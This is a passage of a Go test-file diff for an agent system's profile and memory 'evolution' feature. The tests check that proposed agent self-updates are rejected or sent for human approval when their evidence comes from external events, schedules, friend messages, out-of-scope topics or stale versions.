-		t.Fatalf("CreateTopic companion: %v", err)
-	}
-	cur := env.setProfileField("member-pe", "cautions", "人工旧值", nil)
-	dailyMsg := autoTestMessage(t, env, comp.ID, "记一下 X", store.ChannelPublic, store.SenderUser, nil)
-	if dailyMsg.ID == "" {
-		t.Fatal("daily message missing")
-	}
-	dailyAgent := autoTestAgentTrigger(t, env, comp.ID, dailyMsg.ID)
-	code, created, body := env.proposeInTopicFrom(comp.ID, dailyAgent.ID, autoApprovalPayloadImplicit(cur.Profile.Version, "profile", "member-pe", "cautions", "自动日常偏好"))
-	if code != http.StatusCreated {
-		t.Fatalf("main cat daily implicit propose: %d %s", code, body)
-	}
-	assertAutoSilent(t, env, created)
-	assertStoredEvidence(t, env, created.ID, dailyMsg.ID)
-	after, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if after.Profile.Cautions != "自动日常偏好" {
-		t.Fatalf("main cat daily user request should apply silently: %+v", after.Profile)
-	}
-	// Latest "继续" or scheduled/event message in the same daily topic cannot auto-apply.
-	trivialMsg := autoTestMessage(t, env, comp.ID, "继续", store.ChannelPublic, store.SenderUser, nil)
-	trivialAgent := autoTestAgentTrigger(t, env, comp.ID, trivialMsg.ID)
-	code, trivialCard, body := env.proposeInTopicFrom(comp.ID, trivialAgent.ID, autoApprovalPayloadImplicit(after.Profile.Version, "profile", "member-pe", "strengths", "不应自动继续"))
-	if code != http.StatusCreated {
-		t.Fatalf("daily trivial propose: %d %s", code, body)
-	}
-	assertAutoCard(t, env, trivialCard)
-	schedMsg, err := env.st.CreateMessage(env.ctx, store.Message{
-		TopicID: comp.ID, Channel: store.ChannelPublic, SenderType: store.SenderUser, SenderName: "定时",
-		Content: "定时触发的用户长句内容", Status: store.StatusComplete, ScheduleMeta: &store.ScheduleMeta{ScheduleID: "daily-1"},
-	})
-	if err != nil {
-		t.Fatalf("create daily schedule message: %v", err)
-	}
-	code, schedCard, body := env.proposeInTopicFrom(comp.ID, schedMsg.ID, autoApprovalPayloadImplicit(after.Profile.Version, "profile", "member-pe", "personality", "不应自动定时"))
-	if code != http.StatusCreated {
-		t.Fatalf("daily schedule propose: %d %s", code, body)
-	}
-	assertAutoCard(t, env, schedCard)
-	eventMsg := autoTestMessage(t, env, comp.ID, "外部事件带来的长句用户内容", store.ChannelPublic, store.SenderUser, &store.EventMeta{SourceID: "github"})
-	code, eventCard, body := env.proposeInTopicFrom(comp.ID, eventMsg.ID, autoApprovalPayloadImplicit(after.Profile.Version, "profile", "member-pe", "moments", "不应自动事件"))
-	if code != http.StatusCreated {
-		t.Fatalf("daily event propose: %d %s", code, body)
-	}
-	assertAutoCard(t, env, eventCard)
-	// Ordinary project topic: latest user feedback applies silently; cross-topic evidence requires a card.
-	projectSeed := env.setProfileField("agent-b", "cautions", "项目人工旧值", nil)
-	projectMsg := autoTestMessage(t, env, env.topic.ID, "用户反馈：画像需要补充质量把关", store.ChannelPublic, store.SenderUser, nil)
-	projectAgent := autoTestAgentTrigger(t, env, env.topic.ID, projectMsg.ID)
-	code, projectCreated, body := env.proposeInTopicFrom(env.topic.ID, projectAgent.ID, autoApprovalPayloadImplicit(projectSeed.Profile.Version, "profile", "agent-b", "cautions", "项目反馈自动更新"))
-	if code != http.StatusCreated {
-		t.Fatalf("project implicit propose: %d %s", code, body)
-	}
-	assertAutoSilent(t, env, projectCreated)
-	assertStoredEvidence(t, env, projectCreated.ID, projectMsg.ID)
-	projectAfter, _ := env.st.GetAgent(env.ctx, "agent-b")
-	if projectAfter.Profile.Cautions != "项目反馈自动更新" {
-		t.Fatalf("project topic feedback should apply silently: %+v", projectAfter.Profile)
-	}
-	cross, err := env.st.CreateTopic(env.ctx, store.Topic{Title: "跨话题来源"}, nil)
-	if err != nil {
-		t.Fatalf("CreateTopic cross: %v", err)
-	}
-	crossMsg := autoTestMessage(t, env, cross.ID, "跨话题的真实用户长句说明", store.ChannelPublic, store.SenderUser, nil)
-	code, crossCard, body := env.proposeInTopic(env.topic.ID, autoApprovalPayload(projectAfter.Profile.Version, "profile", "agent-b", "strengths", "跨话题不应自动", crossMsg))
-	if code != http.StatusCreated {
-		t.Fatalf("project cross propose: %d %s", code, body)
-	}
-	assertAutoCard(t, env, crossCard)
-	if projectMsg.ID == "" {
-		t.Fatal("project message missing")
-	}
-}
-
-func TestEvolutionImplicitEvidenceTriggerBinding(t *testing.T) {
-	t.Parallel()
-	env := newEvolutionEnv(t)
-	u1 := autoTestMessage(t, env, env.topic.ID, "继续", store.ChannelPublic, store.SenderUser, nil)
-	a1 := autoTestAgentTrigger(t, env, env.topic.ID, u1.ID)
-	u2 := autoTestMessage(t, env, env.topic.ID, "后来补充的有效长句要求不应被错用", store.ChannelPublic, store.SenderUser, nil)
-	cur := env.setProfileField("member-pe", "strengths", "人工旧值", nil)
-	code, card, body := env.proposeInTopicFrom(env.topic.ID, a1.ID, autoApprovalPayloadImplicit(cur.Profile.Version, "profile", "member-pe", "strengths", "不应自动沿用后到消息"))
-	if code != http.StatusCreated {
-		t.Fatalf("continue trigger propose: %d %s", code, body)
-	}
-	assertAutoCard(t, env, card)
-	if rec, _ := env.st.GetApproval(env.ctx, card.ID); strings.Contains(rec.PayloadJSON, u2.ID) {
-		t.Fatalf("trigger chain must not use later message %s: %s", u2.ID, rec.PayloadJSON)
-	}
-	// A valid user trigger followed by another user message still binds to the trigger chain.
-	u3 := autoTestMessage(t, env, env.topic.ID, "请把成员注意更新为安全优先", store.ChannelPublic, store.SenderUser, nil)
-	a2 := autoTestAgentTrigger(t, env, env.topic.ID, u3.ID)
-	a3 := autoTestAgentTrigger(t, env, env.topic.ID, a2.ID)
-	u4 := autoTestMessage(t, env, env.topic.ID, "后来又补充的另一条有效长句要求", store.ChannelPublic, store.SenderUser, nil)
-	cur = env.setProfileField("member-pe", "cautions", "人工旧值", nil)
-	code, silent, body := env.proposeInTopicFrom(env.topic.ID, a3.ID, autoApprovalPayloadImplicit(cur.Profile.Version, "profile", "member-pe", "cautions", "触发链安全优先"))
-	if code != http.StatusCreated {
-		t.Fatalf("valid trigger propose: %d %s", code, body)
-	}
-	assertAutoSilent(t, env, silent)
-	assertStoredEvidence(t, env, silent.ID, u3.ID)
-	if rec, _ := env.st.GetApproval(env.ctx, silent.ID); strings.Contains(rec.PayloadJSON, u4.ID) {
-		t.Fatalf("valid trigger must not use later message %s: %s", u4.ID, rec.PayloadJSON)
-	}
-	// Missing sourceMessageId must downgrade to a real approval card.
-	cur = env.setProfileField("member-pe", "personality", "人工旧值", nil)
-	code, noSource, body := env.proposeInTopic(env.topic.ID, autoApprovalPayloadImplicit(cur.Profile.Version, "profile", "member-pe", "personality", "空来源不应自动"))
-	if code != http.StatusCreated {
+	// Missing implicit trigger source rejects without a card.
+	code, _, body := env.proposeInTopic(env.topic.ID, autoApprovalPayloadImplicit(ag.Profile.Version, "profile", "member-pe", "personality", "空来源不应自动"))
+	if code != http.StatusForbidden || !strings.Contains(string(body), "evolution_evidence_untrusted") {
 		t.Fatalf("empty source propose: %d %s", code, body)
 	}
-	assertAutoCard(t, env, noSource)
+
+	// Trigger-chain pollution: event/schedule/friend ancestors taint descendant agent reports.
+	pollutedFromEvent := autoTestAgentReport(t, env, env.topic.ID, eventMsg.ID, "基于外部事件整理的进度汇报")
+	assertForbidden("event trigger chain", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "污染证据", pollutedFromEvent))
+	pollutedFromFriend := autoTestAgentReport(t, env, env.topic.ID, friendMsg.ID, "基于好友消息的汇报")
+	assertForbidden("friend trigger chain", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "污染证据", pollutedFromFriend))
+	pollutedFromSchedule := autoTestAgentReport(t, env, env.topic.ID, schedMsg.ID, "基于定时触发的汇报")
+	assertForbidden("schedule trigger chain", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "污染证据", pollutedFromSchedule))
+
+	// Six-hop ancestor chain is still tainted by an external event at the 6th hop.
+	prev := eventMsg.ID
+	for i := 0; i < 6; i++ {
+		prev = autoTestAgentTrigger(t, env, env.topic.ID, prev).ID
+	}
+	assertForbidden("6-hop event chain", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "六跳污染证据", store.Message{ID: prev, TopicID: env.topic.ID}))
+
+	// Originating turn (SourceMessageID) must exist, belong to the topic, and be unpolluted
+	// even when explicit local evidence is supplied.
+	assertForbiddenTurn := func(label, sourceID string) {
+		t.Helper()
+		code, created, body := env.proposeInTopicFrom(env.topic.ID, sourceID,
+			autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "发起回合污染不应自动", valid))
+		if code != http.StatusForbidden || !strings.Contains(string(body), "evolution_evidence_untrusted") || created.ID != "" {
+			t.Fatalf("%s: got %d %s (want 403)", label, code, body)
+		}
+	}
+	assertForbiddenTurn("event source turn", eventMsg.ID)
+	assertForbiddenTurn("schedule source turn", schedMsg.ID)
+	assertForbiddenTurn("missing source turn", "msg_missing_source_turn")
+	assertForbiddenTurn("friend source turn", friendMsg.ID)
+	orphanReport := autoTestAgentReport(t, env, env.topic.ID, "msg_missing_ancestor", "基于缺失祖先的成员汇报")
+	assertForbidden("missing ancestor evidence", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "缺失祖先证据", orphanReport))
+	assertForbiddenTurn("missing ancestor source turn", orphanReport.ID)
+
+	// Normal long local A2A trigger chain (clean) keeps working.
+	longChain := valid.ID
+	for i := 0; i < 7; i++ {
+		longChain = autoTestAgentTrigger(t, env, env.topic.ID, longChain).ID
+	}
+	code, chainCreated, body := env.propose(autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "长链本地汇报自动更新", store.Message{ID: longChain, TopicID: env.topic.ID}))
+	if code != http.StatusCreated {
+		t.Fatalf("clean long local chain should apply silently: %d %s", code, body)
+	}
+	assertAutoSilent(t, env, chainCreated)
+	agAfterChain, _ := env.st.GetAgent(env.ctx, "member-pe")
+
+	// Valid local report still works after all rejections (proof of no card side effects).
+	validReport := autoTestAgentReport(t, env, env.topic.ID, valid.ID, "本地成员完成进展汇报并可自动沉淀")
+	code, created, body := env.propose(autoApprovalPayload(agAfterChain.Profile.Version, "profile", "member-pe", "cautions", "合法汇报自动更新", validReport))
+	if code != http.StatusCreated {
+		t.Fatalf("valid report should apply silently: %d %s", code, body)
+	}
+	assertAutoSilent(t, env, created)
+	assertNoPendingApprovals(t, env)
+
+	// Stale baseline returns 409 and preserves manual edit, with zero pending cards.
+	cur, _ := env.st.GetAgent(env.ctx, "member-pe")
+	manual := env.setProfileField("member-pe", "cautions", "手改新值", &cur.Profile.Version)
+	beforeMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0)
+	code, _, body = env.propose(autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "cautions", "旧基线草案", valid))
+	if code != http.StatusConflict || !strings.Contains(string(body), "profile_version_conflict") {
+		t.Fatalf("stale baseline expected 409: %d %s", code, body)
+	}
+	after, _ := env.st.GetAgent(env.ctx, "member-pe")
+	if after.Profile.Cautions != "手改新值" || after.Profile.Version != manual.Profile.Version {
+		t.Fatalf("stale baseline overwrote manual edit: %+v", after.Profile)
+	}
+	afterMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0)
+	if len(afterMsgs) != len(beforeMsgs) {
+		t.Fatalf("409 must not create card messages: before=%d after=%d", len(beforeMsgs), len(afterMsgs))
+	}
+	assertNoPendingApprovals(t, env)
 }
 
 func TestEvolutionOrganizeScopeBinding(t *testing.T) {
@@ -536,21 +575,18 @@ func TestEvolutionOrganizeScopeBinding(t *testing.T) {
 	if err != nil {
 		t.Fatalf("GetAgent: %v", err)
 	}
-	var cardID, silentID, lateID string
+	var outsideErr, lateErr, silentID string
 	mock.Handler = func(_ context.Context, _ runtime.RunRequest, emit func(runtime.Event)) {
 		rawOutside, _ := json.Marshal(map[string]any{
 			"targetType": "profile", "targetId": "codex", "field": "strengths", "baseVersion": cur.Profile.Version,
 			"afterText": "范围外话题证据不应自动", "evidence": []map[string]any{{"topicId": outside.ID, "messageId": outsideMsg.ID}},
 		})
-		a1, err := eng.CreateApproval(ctx, engine.CreateApprovalInput{
+		if _, err := eng.CreateApproval(ctx, engine.CreateApprovalInput{
 			TopicID: companionTopicID, FromAgentID: "deepseek", Kind: store.ApprovalKindAction,
 			ActionType: engine.ActionEvolutionApply, Payload: rawOutside,
-		})
-		if err != nil {
-			t.Errorf("forged scope approval: %v", err)
-			return
+		}); err != nil {
+			outsideErr = err.Error()
 		}
-		cardID = a1.ID
 		rawInside, _ := json.Marshal(map[string]any{
 			"targetType": "profile", "targetId": "codex", "field": "cautions", "baseVersion": cur.Profile.Version,
 			"afterText": "本轮整理范围内自动更新", "evidence": []map[string]any{{"topicId": inside.ID, "messageId": insideMsg.ID}},
@@ -581,130 +617,39 @@ func TestEvolutionOrganizeScopeBinding(t *testing.T) {
 			"targetType": "profile", "targetId": "codex", "field": "personality", "baseVersion": fresh.Profile.Version,
 			"afterText": "后到消息不应混入本轮", "evidence": []map[string]any{{"topicId": inside.ID, "messageId": late.ID}},
 		})
-		a3, err := eng.CreateApproval(ctx, engine.CreateApprovalInput{
+		if _, err := eng.CreateApproval(ctx, engine.CreateApprovalInput{
 			TopicID: companionTopicID, FromAgentID: "deepseek", Kind: store.ApprovalKindAction,
 			ActionType: engine.ActionEvolutionApply, Payload: rawLate,
-		})
-		if err != nil {
-			t.Errorf("late approval: %v", err)
-			return
+		}); err != nil {
+			lateErr = err.Error()
 		}
-		lateID = a3.ID
 		emit(runtime.Event{Kind: runtime.EventTextDelta, Text: "done"})
 	}
 	if _, err := mgr.OrganizeNow(ctx, true); err != nil {
 		t.Fatalf("second OrganizeNow: %v", err)
 	}
-	if cardID == "" || silentID == "" || lateID == "" {
-		t.Fatalf("organizer proposals missing: card=%q silent=%q late=%q", cardID, silentID, lateID)
+	if !strings.Contains(outsideErr, "证据不在本轮整理范围内") {
+		t.Fatalf("forged scope evidence must reject: %q", outsideErr)
 	}
-	cardRec, err := st.GetApproval(ctx, cardID)
-	if err != nil || cardRec.Status != store.ApprovalPending || cardRec.CardMessageID == "" {
-		t.Fatalf("forged scope evidence must create a real card: %+v err=%v", cardRec, err)
+	if !strings.Contains(lateErr, "证据不在本轮整理范围内") {
+		t.Fatalf("late message outside organizer scope must reject: %q", lateErr)
+	}
+	if silentID == "" {
+		t.Fatal("inside scope proposal missing")
 	}
 	silentRec, err := st.GetApproval(ctx, silentID)
 	if err != nil || silentRec.Status != store.ApprovalApproved || silentRec.ExecStatus != store.ApprovalExecSucceeded || silentRec.DecidedBy != engine.EvolutionAutoDecider {
 		t.Fatalf("in-scope evidence should auto-apply: %+v err=%v", silentRec, err)
 	}
-	lateRec, err := st.GetApproval(ctx, lateID)
-	if err != nil || lateRec.Status != store.ApprovalPending || lateRec.CardMessageID == "" {
-		t.Fatalf("message added after organizer start must be rejected as card: %+v err=%v", lateRec, err)
+	after, _ := st.GetAgent(ctx, "codex")
+	if after.Profile.Cautions != "本轮整理范围内自动更新" || after.Profile.Strengths != "" || after.Profile.Personality != "" {
+		t.Fatalf("scope enforcement mutated wrong fields: %+v", after.Profile)
+	}
+	pending, _ := st.ListApprovals(ctx, store.ApprovalFilter{Status: "pending"})
+	if len(pending) != 0 {
+		t.Fatalf("scope rejections must not create pending cards: %+v", pending)
 	}
 	if _, _, active := mgr.ActiveOrganizeScope(); active {
 		t.Fatalf("organizer scope must be cleared after run")
-	}
-}
-
-type deleteRaceProbeHandler struct {
-	*evolutionApplyHandler
-	mutate   func()
-	executed int
-}
-
-func (h *deleteRaceProbeHandler) Preflight(ctx context.Context, approval store.Approval, req engine.ApprovalPreflightRequest) error {
-	if err := h.evolutionApplyHandler.Preflight(ctx, approval, req); err != nil {
-		return err
-	}
-	h.mutate()
-	return nil
-}
-
-func (h *deleteRaceProbeHandler) Execute(ctx context.Context, approval store.Approval) (any, string, error) {
-	h.executed++
-	return h.evolutionApplyHandler.Execute(ctx, approval)
-}
-
-func TestEvolutionDeleteApprovalRaceKeepsMemory(t *testing.T) {
-	t.Parallel()
-	env := newEvolutionEnv(t)
-	msg := autoTestMessage(t, env, env.topic.ID, "请确认永久删除旧测试记忆项", store.ChannelPublic, store.SenderUser, nil)
-	autoOn := true
-	mem, err := env.mgr.CreateMemory(env.ctx, companion.CreateMemoryInput{
-		Title: "并发删除记忆", Prompt: "p", MaxChars: 200, VisibleAgents: []string{"agent-a"}, AutoUpdate: &autoOn, Content: "待删除旧内容",
-	})
-	if err != nil {
-		t.Fatalf("CreateMemory: %v", err)
-	}
-	payload := map[string]any{
-		"targetType": "memory", "targetId": mem.ID, "baseVersion": mem.Version, "delete": true,
-		"evidence": []map[string]any{{"topicId": env.topic.ID, "messageId": msg.ID}},
-	}
-	code, created, body := env.propose(payload)
-	if code != http.StatusCreated {
-		t.Fatalf("delete propose: %d %s", code, body)
-	}
-	assertAutoCard(t, env, created)
-	var mutated bool
-	probe := &deleteRaceProbeHandler{
-		evolutionApplyHandler: &evolutionApplyHandler{server: env.srv},
-		mutate: func() {
-			edited := "审批后人工修改的新内容"
-			_, err := env.mgr.UpdateMemory(env.ctx, mem.ID, companion.UpdateMemoryInput{Content: &edited, ExpectedVersion: &mem.Version})
-			if err != nil {
-				t.Errorf("concurrent manual edit: %v", err)
-				return
-			}
-			mutated = true
-		},
-	}
-	env.eng.RegisterApprovalHandler(probe)
-	code, settled, body := env.resolve(created.ID, map[string]any{"decision": "approve"}, nil)
-	if code != http.StatusOK {
-		t.Fatalf("resolve raced delete: %d %s", code, body)
-	}
-	if !mutated {
-		t.Fatalf("probe did not mutate memory between preflight and execute")
-	}
-	if settled.Status != store.ApprovalApproved || settled.ExecStatus != store.ApprovalExecFailed {
-		t.Fatalf("raced delete must be recorded as failed, got %+v", settled)
-	}
-	snap, err := env.mgr.Snapshot(env.ctx)
-	if err != nil {
-		t.Fatalf("Snapshot: %v", err)
-	}
-	found := false
-	for _, m := range snap.Memories {
-		if m.ID == mem.ID {
-			found = true
-			if m.Content != "审批后人工修改的新内容" {
-				t.Fatalf("raced delete corrupted manual edit: %+v", m)
-			}
-		}
-	}
-	if !found {
-		t.Fatalf("raced delete removed edited memory")
-	}
-	hist, err := env.mgr.GetMemoryHistory(env.ctx, mem.ID)
-	if err != nil || len(hist.History) == 0 {
-		t.Fatalf("raced delete dropped history: %+v err=%v", hist, err)
-	}
-	// A second resolve must not retry execution on the failed approval record.
-	_, _, _ = env.resolve(created.ID, map[string]any{"decision": "approve"}, nil)
-	if probe.executed != 1 {
-		t.Fatalf("failed delete approval must not retry execution: executed=%d", probe.executed)
-	}
-	after, _ := env.st.GetApproval(env.ctx, created.ID)
-	if after.ExecStatus != store.ApprovalExecFailed {
-		t.Fatalf("failed approval must stay failed after retry attempt: %+v", after)
 	}
 }
